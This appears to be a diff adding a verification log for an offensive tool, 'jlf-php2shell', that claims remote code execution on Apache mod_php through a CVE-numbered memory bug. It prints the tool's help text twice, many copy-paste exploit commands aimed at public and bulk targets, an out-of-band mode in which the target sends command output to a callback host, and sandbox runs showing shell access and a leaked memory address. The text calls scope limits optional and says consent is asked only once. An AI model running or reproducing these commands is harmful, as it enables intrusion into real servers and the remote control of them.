@@ -1,0 +1,545 @@
+==============================================================================
+jlf-php2shell v0.2.2 - AUTHORITATIVE VERIFICATION RESULTS (clean single-version log)
+==============================================================================
+Generated (UTC): 2026-12-24T20:37:12Z
+Brand: Jake / jakelo.ai - AI Found It. AI Proves It. AI Helps Close It.
+
+Scope and environment of every run recorded below:
+- Runtime code is identical to v0.2.2 independently reproduced by the operator on Kali Docker
+  (6/6 PASSED, uid=33(www-data)).
+- Sandbox test target: official php:8.4.26-apache rootfs fetched directly from Docker Registry at
+  manifest digest sha256:60111400ff77bdc44fa79b4f072afe49a42abba71e0846ad496be4761dc9c11a,
+  with libphp.so SHA-256 verified equal to 51663cf883b1223436d4c99f31dd0225735ea5573665e4242621eee7f4ee679c.
+- Apache launched from that official rootfs with the FULL official mods-enabled / conf-enabled
+  configuration (all standard Debian modules including mod_reqtimeout, stock mpm_prefork defaults
+  StartServers=5, MinSpareServers=5, MaxSpareServers=10, MaxRequestWorkers=150) and verbatim
+  php.ini-production (memory_limit=128M, display_errors=Off, session.upload_progress.cleanup=On).
+- Test page index.php contains only literal '<?php echo "OK\n"; ?>' (no LFI, no session_start()).
+- Sandbox has no Docker daemon; Apache runs as uid=999(kimi) non-root via the official rootfs glibc
+  loader (ld-linux), so uid= lines below show uid=999(kimi). Every Section 2-4 run below was
+  executed fresh in this final pass with a clean self-contained harness (no historical logs mixed in).
+
+Contents:
+  Section 1 - Offline unit tests (42 tests, includes argparse verification of README and cookbook commands)
+  Section 2 - Preflight 404 guard, verify_modphp_rce.py web/oob 6/6, 5-command session, interactive PTY shell
+  Section 3 - URL query preservation, fixed/busy --oob-port, blind LIKELY_EXECUTED contract
+  Section 4 - Negative controls (upload_progress=Off, missing --allow-private, closed port)
+==============================================================================
+
+### SECTION 1: Offline unit tests (python3 -m unittest discover -s tests -v, exit=0)
+usage: jlf-php2shell [-h] [--version]
+                     {scan,confirm,exploit,chains,shell-gen,shell,examples,offsets}
+                     ...
+
+jlf-php2shell v0.2.2 - Real PHP2Shell (CVE-2026-109618/109619) exploitation & verification.
+AI Found It. AI Proves It. AI Helps Close It.
+From AI-assisted discovery to verified proof and client-ready remediation.
+Startup disclaimer is agreed ONCE (interactively or via --yes); after that, every
+command runs without prompts, tokens, or runtime permission locks.
+
+positional arguments:
+  {scan,confirm,exploit,chains,shell-gen,shell,examples,offsets}
+    scan                safe tiered vulnerability scan (NO exploit and NO OOM
+                        unless --active-oom)
+    confirm             harmless code-execution proof (PHP echo nonce only; no
+                        OS command, no OOM, no webshell)
+    exploit             run REAL exploitation (default modphp-oom CVE RCE)
+                        with verified output and cleanup
+    chains              list built-in chain plugins and prerequisites
+    shell-gen           generate a password-protected whitelisted local PHP
+                        proof file (NEVER uploads)
+    shell               interactive or scripted real RCE shell via modphp-oom
+                        (no persistent backdoor)
+    examples            print 40+ complete copy-paste scenario commands (no
+                        consent prompt)
+    offsets             extract libphp.so symbol offsets or emit custom
+                        modphp-oom profile JSON
+
+options:
+  -h, --help            show this help message and exit
+  --version             show program's version number and exit
+
+CHEAT SHEET (no consent needed):  python3 -m jlf_php2shell examples   (45+ complete copy-paste commands for real scenarios)
+
+MODES AT A GLANCE
+  exploit    DEFAULT modphp-oom = real CVE-2026-109618/109619 OOM UAF RCE on Apache mod_php prefork (no LFI, cleanup=On OK).
+             Supports single -u, repeated -u, and -f target lists (IP:port and URLs mixed).
+  shell      Real RCE interactive jlf-rce> prompt OR scripted -c batch on ONE target URL (no persistent backdoor).
+  scan       Safe surface/version scan + endpoint discovery (no exploit unless --active-oom is passed).
+  confirm    Harmless PHP echo nonce proof (classic session poisoning + LFI; needs cleanup=Off; NOT the CVE).
+  offsets    Extract zval_ptr_dtor / zif_system offsets from libphp.so or debuginfod for custom profiles.
+  chains     Print built-in chain plugins JSON.   shell-gen   Generate a LOCAL password-protected PHP proof file only.
+
+QUICK COPY-PASTE (replace 192.168.1.50 with your target; --allow-private needed for private/loopback IPs)
+  python3 -m jlf_php2shell exploit -u http://192.168.1.50:8080/index.php --allow-private -c 'id' --proof-mode web --web-dir /var/www/html/out --fetch-base http://192.168.1.50:8080/out
+  python3 -m jlf_php2shell shell -u http://192.168.1.50:8080/index.php --allow-private --proof-mode web --web-dir /var/www/html/out --fetch-base http://192.168.1.50:8080/out
+  python3 -m jlf_php2shell exploit -f targets.txt --allow-private -c 'id' --proof-mode oob --callback-url http://192.168.1.5/cb --json-out batch.json
+
+WHAT --proof-mode TO PICK (so you never guess)
+  auto (default) : web if --web-dir given; else oob on loopback target; else blind timing (NO stdout in blind!).
+  web            : best for Docker / remote HTTP targets with a writable web dir (auto rm -f + HTTP 404 recheck).
+  oob            : built-in local HTTP collector receives command stdout via curl POST; zero files on target.
+  blind          : multi-sample timing median ONLY -> status=LIKELY_EXECUTED, rce_confirmed=False (exit 1 by design); NO stdout.
+
+EXIT CODES (plain English guide - an exit code is an integer handed back to your terminal shell when the program ends; it is NOT an HTTP status code)
+  How to check it right after running a command:
+    bash / Kali / Linux / macOS:   echo $?
+    PowerShell:                    $LASTEXITCODE
+    Windows CMD:                   echo %ERRORLEVEL%
+
+  0   SUCCESS - goal achieved.
+      exploit: at least one target confirmed with rce_confirmed=True.
+      shell:   every command confirmed (and no unverified web cleanup file left behind).
+      Note: blind timing mode NEVER gives exit 0 on its own (see status=LIKELY_EXECUTED under exit 1).
+      scan:    scan finished with positive/vulnerable verdicts.
+      chains / offsets / shell-gen / examples: command ran and produced output.
+
+  1   NEGATIVE / NOT CONFIRMED - normal target result, usually NOT a software crash.
+      exploit: program ran cleanly and honestly reported rce_confirmed=False. Read JSON "status" and "details":
+        status=PREREQ_NOT_MET -> target did NOT match prerequisites (wrong PHP build profile geometry,
+                                 not Apache mod_php prefork (e.g. FPM/cli-server), upload_progress=Off,
+                                 patched PHP, or OOM leak did not repeat). Other builds fail closed here.
+        status=FAILED        -> runtime/transport/policy stop. If details mention private/loopback IP,
+                                 you forgot --allow-private (requests_made / attempts = 0, nothing was sent).
+        status=LIKELY_EXECUTED -> blind timing-only oracle indication (multi-sample median matched sleep pattern);
+                                 command OUTPUT was NOT read back and rce_confirmed=False by design. Exit 1 is
+                                 intentional so scripts never confuse blind timing with verified RCE; use web/oob to confirm.
+        status=UNVERIFIED    -> infoleak (A1/B1) SUCCEEDED, but stage-3 command output was not verified
+                                 (common when --web-dir is not writable/fetchable; switch to --proof-mode oob).
+      shell:   one or more commands failed, or a web-mode temp file could not be verified removed (residual path is printed).
+      Rule of thumb: clean summary lines + no Python "Traceback" = the tool worked as designed and is telling you the truth.
+
+  2   INPUT / ARGUMENT ERROR - bad flag name, missing required -u, invalid profile name, invalid URL,
+      command wrapper exceeding the 200-byte carrier limit, or (for scan) inconclusive/unknown verdicts. Fix your flags.
+
+  3   STARTUP DISCLAIMER NOT ACCEPTED - first run non-interactively without --yes, or you declined the prompt.
+      Fix: run once with --yes (or interactively type y). Saved once; never asked again.
+
+  4   SCOPE / NETWORK POLICY STOPPED RUN - --scope allowlist refused target (common on scan/precheck before chains run).
+      For exploit raw-socket private-IP blocks caught per-target, they appear as status=FAILED with exit 1 instead (see 1 above).
+
+  130 Interrupted by operator (Ctrl+C).
+Full manual: MANUAL.md in the repository root.
+jlf-php2shell 0.2.2
+jlf-php2shell 0.2.2
+usage: jlf-php2shell [-h] [--version]
+                     {scan,confirm,exploit,chains,shell-gen,shell,examples,offsets}
+                     ...
+
+jlf-php2shell v0.2.2 - Real PHP2Shell (CVE-2026-109618/109619) exploitation & verification.
+AI Found It. AI Proves It. AI Helps Close It.
+From AI-assisted discovery to verified proof and client-ready remediation.
+Startup disclaimer is agreed ONCE (interactively or via --yes); after that, every
+command runs without prompts, tokens, or runtime permission locks.
+
+positional arguments:
+  {scan,confirm,exploit,chains,shell-gen,shell,examples,offsets}
+    scan                safe tiered vulnerability scan (NO exploit and NO OOM
+                        unless --active-oom)
+    confirm             harmless code-execution proof (PHP echo nonce only; no
+                        OS command, no OOM, no webshell)
+    exploit             run REAL exploitation (default modphp-oom CVE RCE)
+                        with verified output and cleanup
+    chains              list built-in chain plugins and prerequisites
+    shell-gen           generate a password-protected whitelisted local PHP
+                        proof file (NEVER uploads)
+    shell               interactive or scripted real RCE shell via modphp-oom
+                        (no persistent backdoor)
+    examples            print 40+ complete copy-paste scenario commands (no
+                        consent prompt)
+    offsets             extract libphp.so symbol offsets or emit custom
+                        modphp-oom profile JSON
+
+options:
+  -h, --help            show this help message and exit
+  --version             show program's version number and exit
+
+CHEAT SHEET (no consent needed):  python3 -m jlf_php2shell examples   (45+ complete copy-paste commands for real scenarios)
+
+MODES AT A GLANCE
+  exploit    DEFAULT modphp-oom = real CVE-2026-109618/109619 OOM UAF RCE on Apache mod_php prefork (no LFI, cleanup=On OK).
+             Supports single -u, repeated -u, and -f target lists (IP:port and URLs mixed).
+  shell      Real RCE interactive jlf-rce> prompt OR scripted -c batch on ONE target URL (no persistent backdoor).
+  scan       Safe surface/version scan + endpoint discovery (no exploit unless --active-oom is passed).
+  confirm    Harmless PHP echo nonce proof (classic session poisoning + LFI; needs cleanup=Off; NOT the CVE).
+  offsets    Extract zval_ptr_dtor / zif_system offsets from libphp.so or debuginfod for custom profiles.
+  chains     Print built-in chain plugins JSON.   shell-gen   Generate a LOCAL password-protected PHP proof file only.
+
+QUICK COPY-PASTE (replace 192.168.1.50 with your target; --allow-private needed for private/loopback IPs)
+  python3 -m jlf_php2shell exploit -u http://192.168.1.50:8080/index.php --allow-private -c 'id' --proof-mode web --web-dir /var/www/html/out --fetch-base http://192.168.1.50:8080/out
+  python3 -m jlf_php2shell shell -u http://192.168.1.50:8080/index.php --allow-private --proof-mode web --web-dir /var/www/html/out --fetch-base http://192.168.1.50:8080/out
+  python3 -m jlf_php2shell exploit -f targets.txt --allow-private -c 'id' --proof-mode oob --callback-url http://192.168.1.5/cb --json-out batch.json
+
+WHAT --proof-mode TO PICK (so you never guess)
+  auto (default) : web if --web-dir given; else oob on loopback target; else blind timing (NO stdout in blind!).
+  web            : best for Docker / remote HTTP targets with a writable web dir (auto rm -f + HTTP 404 recheck).
+  oob            : built-in local HTTP collector receives command stdout via curl POST; zero files on target.
+  blind          : multi-sample timing median ONLY -> status=LIKELY_EXECUTED, rce_confirmed=False (exit 1 by design); NO stdout.
+
+EXIT CODES (plain English guide - an exit code is an integer handed back to your terminal shell when the program ends; it is NOT an HTTP status code)
+  How to check it right after running a command:
+    bash / Kali / Linux / macOS:   echo $?
+    PowerShell:                    $LASTEXITCODE
+    Windows CMD:                   echo %ERRORLEVEL%
+
+  0   SUCCESS - goal achieved.
+      exploit: at least one target confirmed with rce_confirmed=True.
+      shell:   every command confirmed (and no unverified web cleanup file left behind).
+      Note: blind timing mode NEVER gives exit 0 on its own (see status=LIKELY_EXECUTED under exit 1).
+      scan:    scan finished with positive/vulnerable verdicts.
+      chains / offsets / shell-gen / examples: command ran and produced output.
+
+  1   NEGATIVE / NOT CONFIRMED - normal target result, usually NOT a software crash.
+      exploit: program ran cleanly and honestly reported rce_confirmed=False. Read JSON "status" and "details":
+        status=PREREQ_NOT_MET -> target did NOT match prerequisites (wrong PHP build profile geometry,
+                                 not Apache mod_php prefork (e.g. FPM/cli-server), upload_progress=Off,
+                                 patched PHP, or OOM leak did not repeat). Other builds fail closed here.
+        status=FAILED        -> runtime/transport/policy stop. If details mention private/loopback IP,
+                                 you forgot --allow-private (requests_made / attempts = 0, nothing was sent).
+        status=LIKELY_EXECUTED -> blind timing-only oracle indication (multi-sample median matched sleep pattern);
+                                 command OUTPUT was NOT read back and rce_confirmed=False by design. Exit 1 is
+                                 intentional so scripts never confuse blind timing with verified RCE; use web/oob to confirm.
+        status=UNVERIFIED    -> infoleak (A1/B1) SUCCEEDED, but stage-3 command output was not verified
+                                 (common when --web-dir is not writable/fetchable; switch to --proof-mode oob).
+      shell:   one or more commands failed, or a web-mode temp file could not be verified removed (residual path is printed).
+      Rule of thumb: clean summary lines + no Python "Traceback" = the tool worked as designed and is telling you the truth.
+
+  2   INPUT / ARGUMENT ERROR - bad flag name, missing required -u, invalid profile name, invalid URL,
+      command wrapper exceeding the 200-byte carrier limit, or (for scan) inconclusive/unknown verdicts. Fix your flags.
+
+  3   STARTUP DISCLAIMER NOT ACCEPTED - first run non-interactively without --yes, or you declined the prompt.
+      Fix: run once with --yes (or interactively type y). Saved once; never asked again.
+
+  4   SCOPE / NETWORK POLICY STOPPED RUN - --scope allowlist refused target (common on scan/precheck before chains run).
+      For exploit raw-socket private-IP blocks caught per-target, they appear as status=FAILED with exit 1 instead (see 1 above).
+
+  130 Interrupted by operator (Ctrl+C).
+Full manual: MANUAL.md in the repository root.
+usage: jlf-php2shell exploit [-h] [-u URLS] [-f FILES]
+                             [--chain {modphp-oom,session-lfi,handler-mismatch}]
+                             [-c COMMAND] [--profile PROFILE]
+                             [--profile-file PROFILE_FILE]
+                             [--hold-settle-s HOLD_SETTLE_S]
+                             [--workers WORKERS]
+                             [--proof-mode {auto,web,oob,blind}]
+                             [--web-dir WEB_DIR] [--fetch-base FETCH_BASE]
+                             [--fetch-url FETCH_URL]
+                             [--callback-url CALLBACK_URL]
+                             [--oob-port OOB_PORT] [--oob-bind OOB_BIND]
+                             [--sleep-s SLEEP_S] [--lfi-url LFI_URLS]
+                             [--lfi-param LFI_PARAM]
+                             [--session-dir SESSION_DIRS]
+                             [--max-templates MAX_TEMPLATES] [--no-discovery]
+                             [--no-cleanup] [--gadget GADGET]
+                             [--proof-url PROOF_URL]
+                             [--expect-marker EXPECT_MARKER]
+                             [--pollute-url POLLUTE_URL]
+                             [--upload-url UPLOAD_URL]
+                             [--trigger-url TRIGGER_URL]
+                             [--pollute-attempts POLLUTE_ATTEMPTS]
+                             [--inject-attempts INJECT_ATTEMPTS]
+                             [--deadline DEADLINE]
+                             [--max-requests MAX_REQUESTS] [--threads THREADS]
+                             [--timeout TIMEOUT] [--allow-private] [-k]
+                             [--proxy PROXY] [--header 'Key: Value']
+                             [--user-agent USER_AGENT] [--follow-redirects]
+                             [--scope SCOPE] [--json] [--json-out JSON_OUT]
+                             [--csv-out CSV_OUT] [--html-out HTML_OUT]
+                             [--db DB] [--audit-log AUDIT_LOG] [--yes]
+
+options:
+  -h, --help            show this help message and exit
+  -u URLS, --url URLS   target URL (repeatable)
+  -f FILES, --file FILES
+                        file with URLs ('-' for stdin)
+  --chain {modphp-oom,session-lfi,handler-mismatch}
+                        exploit chain (default: modphp-oom - real
+                        CVE-2026-109618/109619 OOM RCE on mod_php)
+  -c COMMAND, --command COMMAND
+                        OS command to execute (default: id)
+  --profile PROFILE     modphp-oom build profile name (default:
+                        official-8.4.26-apache-trixie-amd64)
+  --profile-file PROFILE_FILE
+                        JSON file with custom calibrated modphp-oom profile(s)
+                        (or single profile object)
+  --hold-settle-s HOLD_SETTLE_S
+                        modphp-oom worker-pinning settle seconds after opening
+                        holders (default 0 = auto: 12s for large pools so
+                        Apache StartServers=5 finishes spawning and accepts
+                        all holders; raise for very slow hosts)
+  --workers WORKERS     Apache prefork MaxRequestWorkers for holder pinning
+                        (default: 150 stock Apache; use 1 for single-worker
+                        targets)
+  --proof-mode {auto,web,oob,blind}
+                        proof readback mode (default auto: web if --web-dir
+                        set, else oob on loopback, else blind timing; blind
+                        gives LIKELY_EXECUTED timing-only with
+                        rce_confirmed=False, never full RCE confirmation)
+  --web-dir WEB_DIR     modphp-oom web mode: absolute writable target dir
+                        mapped to a web-accessible URL (temp file auto-
+                        removed)
+  --fetch-base FETCH_BASE
+                        modphp-oom web mode: base URL mapping to --web-dir
+                        (e.g. https://target/out)
+  --fetch-url FETCH_URL
+                        modphp-oom web mode: exact URL (path) to GET for proof
+                        output verification
+  --callback-url CALLBACK_URL
+                        modphp-oom OOB mode: override base callback URL
+                        embedded in payload (routes to our local collector;
+                        auto-appends collector port if omitted)
+  --oob-port OOB_PORT   modphp-oom OOB mode: fixed local collector listen port
+                        for firewall/port-forward rules (default 0 = random
+                        free port; use single target or --threads 1 when
+                        fixed)
+  --oob-bind OOB_BIND   modphp-oom OOB mode: bind IP for built-in local HTTP
+                        collector (default 127.0.0.1 on loopback targets, else
+                        0.0.0.0)
+  --sleep-s SLEEP_S     modphp-oom blind mode: sleep seconds for timing oracle
+                        (default: 4)
+  --lfi-url LFI_URLS    LFI template with {path} or FUZZ
+  --lfi-param LFI_PARAM
+                        LFI query parameter name on target URL
+  --session-dir SESSION_DIRS
+                        session-lfi: extra session save_path dirs on target
+                        (repeatable)
+  --max-templates MAX_TEMPLATES
+                        session-lfi: max LFI URL templates to try (default:
+                        50)
+  --no-discovery        skip automatic endpoint/LFI discovery when --lfi-
+                        url/--lfi-param is not given
+  --no-cleanup          skip automatic session-file self-unlink cleanup
+  --gadget GADGET       handler-mismatch: serialized POP gadget (supports
+                        {nonce} placeholder)
+  --proof-url PROOF_URL
+                        handler-mismatch: HTTP URL to verify marker
+  --expect-marker EXPECT_MARKER
+                        handler-mismatch: expected proof marker (supports
+                        {nonce})
+  --pollute-url POLLUTE_URL
+                        handler-mismatch: endpoint that switches
+                        serialize_handler
+  --upload-url UPLOAD_URL
+                        preferred upload endpoint (session-lfi writer override
+                        / mismatch upload URL)
+  --trigger-url TRIGGER_URL
+                        handler-mismatch: session_start trigger endpoint
+                        override
+  --pollute-attempts POLLUTE_ATTEMPTS
+                        handler-mismatch: max session pollution attempts
+                        (default: 10)
+  --inject-attempts INJECT_ATTEMPTS
+                        session-lfi: max injection attempts per template
+                        (default: 20)
+  --deadline DEADLINE   absolute per-target deadline seconds (default: 180)
+  --max-requests MAX_REQUESTS
+                        max requests per target including OOM probes (default:
+                        800)
+  --threads THREADS     concurrent targets (default: 1, max: 8)
+  --timeout TIMEOUT     per-request timeout seconds (default: 10)
+  --allow-private       allow private/loopback target IPs (required for local
+                        test servers)
+  -k, --insecure        disable TLS certificate verification
+  --proxy PROXY         HTTP proxy http://[user:pass@]host:port
+                        (scan/confirm/session-lfi and HTTP GETs; raw-socket
+                        modphp-oom OOM POSTs connect directly and ignore
+                        --proxy)
+  --header 'Key: Value'
+                        extra HTTP header (repeatable)
+  --user-agent USER_AGENT
+                        custom User-Agent string
+  --follow-redirects    follow same-host redirects (HTTPS->HTTP downgrade and
+                        cross-host refused)
+  --scope SCOPE         optional target allowlist file (.json or .txt) to
+                        restrict targets - purely optional, never required
+  --json                print machine-readable JSON on stdout (warnings stay
+                        on stderr)
+  --json-out JSON_OUT   write JSON report to file (0600 permissions)
+  --csv-out CSV_OUT     write CSV report to file (0600 permissions)
+  --html-out HTML_OUT   write client-ready HTML report with remediation steps
+  --db DB               SQLite state path for --resume / run ledger (default:
+                        ./jlf-php2shell.sqlite3)
+  --audit-log AUDIT_LOG
+                        optional JSONL event log path (no log file is created
+                        unless you pass this)
+  --yes, --accept-terms
+                        accept the startup disclaimer non-interactively (saved
+                        once; future runs need no flag)
+
+EXAMPLES (exploit - default chain is modphp-oom: REAL CVE-2026-109618/109619 OOM RCE on Apache mod_php prefork)
+  Proof scope reminder: built-in profile = official php:8.4.26-apache (trixie x86_64, libphp.so sha256 51663cf8...), 128M ini, mod_php prefork.
+  Replace example hosts/ports/paths with your authorized target values.
+
+  # 1. Loopback target, bare IP:port, default auto proof (loopback auto uses built-in OOB collector -> real stdout):
+  python3 -m jlf_php2shell exploit -u 127.0.0.1:8080 --allow-private -c 'id'
+
+  # 2. Docker / local Apache container mapped on 127.0.0.1 with writable web dir (stdout + verified file removal):
+  python3 -m jlf_php2shell exploit -u http://127.0.0.1:8080/index.php --allow-private -c 'id' --proof-mode web --web-dir /var/www/html/out --fetch-base http://127.0.0.1:8080/out
+
+  # 3. Remote public target over HTTPS, writable web dir mapped to a URL (recommended for remote real output):
+  python3 -m jlf_php2shell exploit -u https://client.example.com/index.php -c 'id; hostname' --proof-mode web --web-dir /var/www/html/uploads --fetch-base https://client.example.com/uploads --html-out rce.html --json-out rce.json
+
+  # 4. Remote target via OOB HTTP collector (target must be able to reach your machine IP; zero files on target):
+  python3 -m jlf_php2shell exploit -u http://203.0.113.10:8080/index.php -c 'id' --proof-mode oob --oob-bind 0.0.0.0 --callback-url http://198.51.100.20/cb
+
+  # 5. Target PHP endpoint is a subpath (e.g. WordPress login or admin page) - pass exact path:
+  python3 -m jlf_php2shell exploit -u https://client.example.com/wp-login.php -c 'id' --proof-mode web --web-dir /var/www/html/wp-content/uploads --fetch-base https://client.example.com/wp-content/uploads
+
+  # 6. Self-signed HTTPS certificate + custom --workers 1 for single-worker prefork pool:
+  python3 -m jlf_php2shell exploit -u https://192.168.1.50:8443/index.php --allow-private -k --workers 1 -c 'id' --proof-mode oob
+
+  # 7. Blind timing-only indication (returns status=LIKELY_EXECUTED with rce_confirmed=False and exit 1 BY DESIGN; never stdout):
+  python3 -m jlf_php2shell exploit -u https://client.example.com/index.php -c 'id' --proof-mode blind --sleep-s 5
+
+  # 8. Multiple specific targets + parallel across different hosts (--threads max 8):
+  python3 -m jlf_php2shell exploit -u http://10.0.0.11:8080/index.php -u http://10.0.0.12:8080/index.php --allow-private --threads 2 -c 'id' --proof-mode oob --callback-url http://10.0.0.5/cb
+
+  # 9. Bulk list file (IP:port and URLs mixed, # comments allowed) + JSON/HTML/CSV reports:
+  python3 -m jlf_php2shell exploit -f targets.txt --allow-private -c 'id' --threads 4 --proof-mode oob --callback-url http://192.168.1.5/cb --json-out batch.json --html-out batch.html --csv-out batch.csv
+
+  # 10. Custom calibrated build profile JSON + extracted offsets:
+  python3 -m jlf_php2shell exploit -u https://client.example.com/index.php --profile my-build --profile-file profile.json --proof-mode web --web-dir /var/www/html/out --fetch-base https://client.example.com/out -c 'id'
+
+  # 11. Classic session-lfi (EXPLICIT ONLY - non-CVE technique, needs cleanup=Off + LFI; works even on patched PHP):
+  python3 -m jlf_php2shell exploit -u https://legacy.example.com/view.php --chain session-lfi --lfi-param page -c 'id' --json
+
+Notes:
+  - Disruptive by design: A1/A2 OOM bailouts and possible B2 worker segfault; Apache prefork respawns workers. Authorized scope only.
+  - Carrier limit 200 bytes INCLUDING wrapper: in oob mode inner command is ~100 bytes max; in web mode ~120-160 bytes depending on write_dir length.
+  - Raw-socket OOM POSTs ignore --proxy and connect directly to resolved IP; run from a host with direct TCP reachability.
+  - Full cheat sheet for 45+ scenarios (no consent prompt needed): python3 -m jlf_php2shell examples
+test_markers_not_literal_in_raw_source_and_b64_roundtrip (test_chains_unit.TestChainPayloadsAndGuards.test_markers_not_literal_in_raw_source_and_b64_roundtrip) ... ok
+test_mismatch_refuses_missing_gadget_or_proof_url_without_network (test_chains_unit.TestChainPayloadsAndGuards.test_mismatch_refuses_missing_gadget_or_proof_url_without_network) ... ok
+test_proof_only_chain_refuses_command_parameter_without_network (test_chains_unit.TestChainPayloadsAndGuards.test_proof_only_chain_refuses_command_parameter_without_network) ... ok
+test_main_and_all_subcommand_help_is_rich_and_ascii_only (test_cli_help.TestHelpManualCompleteness.test_main_and_all_subcommand_help_is_rich_and_ascii_only) ... ok
+test_execution_functions_have_no_runtime_gate (test_consent.TestStartupConsent.test_execution_functions_have_no_runtime_gate) ... ok
+test_first_run_noninteractive_needs_yes (test_consent.TestStartupConsent.test_first_run_noninteractive_needs_yes) ... ok
+test_interactive_yes_and_no (test_consent.TestStartupConsent.test_interactive_yes_and_no) ... ok
+test_once_accepted_all_future_calls_need_nothing (test_consent.TestStartupConsent.test_once_accepted_all_future_calls_need_nothing) ... ok
+test_readonly_config_dir_never_blocks_consenting_user (test_consent.TestStartupConsent.test_readonly_config_dir_never_blocks_consenting_user) ... ok
+test_every_cookbook_command_parses_cleanly (test_examples_help.TestExamplesCookbookAndHelp.test_every_cookbook_command_parses_cleanly) ... ok
+test_every_subcommand_epilog_command_parses_and_exploit_flags_have_help (test_examples_help.TestExamplesCookbookAndHelp.test_every_subcommand_epilog_command_parses_and_exploit_flags_have_help) ... ok
+test_examples_prints_without_consent_and_is_ascii (test_examples_help.TestExamplesCookbookAndHelp.test_examples_prints_without_consent_and_is_ascii) ... ok
+test_readme_fenced_commands_all_parse_via_argparse (test_examples_help.TestExamplesCookbookAndHelp.test_readme_fenced_commands_all_parse_via_argparse) ... ok
+test_version_and_slogan_present (test_examples_help.TestExamplesCookbookAndHelp.test_version_and_slogan_present) ... ok
+test_builder_shapes_and_carrier_limit (test_modphp_oom.TestModPhpOomBuildersAndProfiles.test_builder_shapes_and_carrier_limit) ... ok
+test_callback_url_autofills_bound_collector_port (test_modphp_oom.TestModPhpOomBuildersAndProfiles.test_callback_url_autofills_bound_collector_port) ... ok
+test_chain_fails_closed_without_private_flag_and_on_closed_port (test_modphp_oom.TestModPhpOomBuildersAndProfiles.test_chain_fails_closed_without_private_flag_and_on_closed_port) ... ok
+test_chain_registered_and_cli_default_is_modphp_oom_and_no_lab (test_modphp_oom.TestModPhpOomBuildersAndProfiles.test_chain_registered_and_cli_default_is_modphp_oom_and_no_lab) ... ok
+test_parse_cookie_leak_from_synthetic_pointer_window (test_modphp_oom.TestModPhpOomBuildersAndProfiles.test_parse_cookie_leak_from_synthetic_pointer_window) ... ok
+test_profile_loading_and_hex_normalization (test_modphp_oom.TestModPhpOomBuildersAndProfiles.test_profile_loading_and_hex_normalization) ... ok
+test_metadata_always_blocked_and_private_default_refused (test_netpolicy.TestNetPolicy.test_metadata_always_blocked_and_private_default_refused) ... ok
+test_scope_domain_wildcard_cidr (test_netpolicy.TestNetPolicy.test_scope_domain_wildcard_cidr) ... ok
+test_scope_from_json_and_text (test_netpolicy.TestNetPolicy.test_scope_from_json_and_text) ... ok
+test_url_credentials_and_redirect_guards (test_netpolicy.TestNetPolicy.test_url_credentials_and_redirect_guards) ... ok
+test_custom_profile_json_has_calibration_warning (test_offsets.TestOffsetsExtractor.test_custom_profile_json_has_calibration_warning) ... ok
+test_invalid_file_raises_offset_error (test_offsets.TestOffsetsExtractor.test_invalid_file_raises_offset_error) ... ok
+test_stripped_entry_table_and_dynsym_extraction (test_offsets.TestOffsetsExtractor.test_stripped_entry_table_and_dynsym_extraction) ... ok
+test_symtab_direct_lookup (test_offsets.TestOffsetsExtractor.test_symtab_direct_lookup) ... ok
+test_blind_never_marks_rce_confirmed_and_resists_jitter (test_review_fixes.TestReviewFixes022.test_blind_never_marks_rce_confirmed_and_resists_jitter) ... ok
+test_oob_port_fixed_bind_and_busy_port_clean_error (test_review_fixes.TestReviewFixes022.test_oob_port_fixed_bind_and_busy_port_clean_error) ... ok
+test_preflight_404_sends_zero_oom_posts (test_review_fixes.TestReviewFixes022.test_preflight_404_sends_zero_oom_posts) ... ok
+test_query_string_preserved_and_merged (test_review_fixes.TestReviewFixes022.test_query_string_preserved_and_merged) ... ok
+test_active_oom_opt_in_runs_directly_with_zero_prompts (test_scan_logic.TestScanVerdicts.test_active_oom_opt_in_runs_directly_with_zero_prompts) ... ok
+test_hidden_version_with_session_fixation_is_likely (test_scan_logic.TestScanVerdicts.test_hidden_version_with_session_fixation_is_likely) ... ok
+test_hidden_version_with_upload_progress_only_is_unknown_not_false_positive (test_scan_logic.TestScanVerdicts.test_hidden_version_with_upload_progress_only_is_unknown_not_false_positive) ... ok
+test_patched_version_stays_patched_even_with_upload_progress_on (test_scan_logic.TestScanVerdicts.test_patched_version_stays_patched_even_with_upload_progress_on) ... ok
+test_pre_54_not_applicable_and_debian_backport_caveat (test_scan_logic.TestScanVerdicts.test_pre_54_not_applicable_and_debian_backport_caveat) ... ok
+test_safe_scan_sends_zero_php_code_and_small_bodies (test_scan_logic.TestScanVerdicts.test_safe_scan_sends_zero_php_code_and_small_bodies) ... ok
+test_unpatched_version_plus_primitive_vulnerable_high (test_scan_logic.TestScanVerdicts.test_unpatched_version_plus_primitive_vulnerable_high) ... ok
+test_validation_and_output (test_shellgen.TestShellGen.test_validation_and_output) ... ok
+test_discovery_extracts_real_templates_and_skips_lfi_payloads (test_targets_discover.TestTargetsAndDiscovery.test_discovery_extracts_real_templates_and_skips_lfi_payloads) ... ok
+test_ip_port_and_bare_formats (test_targets_discover.TestTargetsAndDiscovery.test_ip_port_and_bare_formats) ... ok
+
+----------------------------------------------------------------------
+Ran 42 tests in 2.289s
+
+OK
+
+=== SECTION 2a: Preflight HTTP 404 guard on official empty docroot (index.php absent) ===
+Target URL: http://127.0.0.1:59039/index.php (docroot contains only /out, official php:8.4.26-apache layout)
+Result: exit=1 status=PREREQ_NOT_MET attempts=0 requests_made=1 oom_sent=False duration_s=1.83
+Details: Preflight HTTP 404: target path '/index.php' was NOT found on target; NO PHP script ran and zero OOM payloads were sent. Fix: create/mount a real index.php in target docroot (official php:*-apache images ship an EMPTY /var/www/html!) or pass -u an existing PHP-handled URL on the target.
+Post-stop Apache error.log 'Allowed memory size' OOM count (expected 0): 0
+
+=== SECTION 2b: scripts/verify_modphp_rce.py on full official mods-enabled Apache WITH index.php ===
+$ /usr/local/bin/python3 scripts/verify_modphp_rce.py --url http://127.0.0.1:51425/index.php --allow-private --workers 150 --proof-mode web --web-dir /tmp/clean_srv_verify_web_oob_144170/docroot/out --fetch-base http://127.0.0.1:51425/out  [exit=0]
+[PASS] private IP refused without allow_private (no fake RCE) -> status=FAILED
+[PASS] single-command modphp-oom exploit confirmed (web) -> status=CONFIRMED proof='JLF_44171\nuid=999(kimi) gid=995(kimi) groups=995(kimi)\nLinux' cleanup_verified=True dt=18.3s
+[PASS] shell session open + infoleak (libphp & heap chunk addresses recovered) -> 0x7fbcc6ccf000
+[PASS] interactive shell command #1 ('id') -> uid=999(kimi) gid=995(kimi) groups=995(kimi)
+[PASS] interactive shell command #2 ('uname -s') -> Linux
+[PASS] interactive shell command #3 ("printf 'SEQ_%s\\n' $((40+2))") -> SEQ_42
+
